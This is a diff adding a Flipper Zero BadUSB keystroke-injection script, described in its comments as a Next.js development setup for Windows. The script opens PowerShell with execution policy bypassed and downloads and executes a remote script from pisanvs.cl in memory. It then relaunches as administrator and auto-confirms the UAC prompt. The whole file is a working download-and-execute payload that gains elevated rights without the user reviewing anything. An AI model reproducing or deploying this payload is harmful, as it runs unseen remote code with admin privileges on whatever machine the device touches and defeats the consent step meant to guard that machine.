@@ -1,0 +1,12 @@
+REM pisanvs.cl/build - Flipper Zero BadUSB: Next.js dev setup on Windows
+REM Copy to SD card: badusb/build.txt
+DELAY 1000
+GUI r
+DELAY 600
+STRING powershell -NoExit -NoP -EP Bypass -C "iex(New-Object Net.WebClient).DownloadString('https://pisanvs.cl/build.ps1')"
+DELAY 300
+REM Ctrl+Shift+Enter = run as administrator
+CTRL-SHIFT ENTER
+DELAY 2000
+REM Accept the UAC prompt
+ALT y
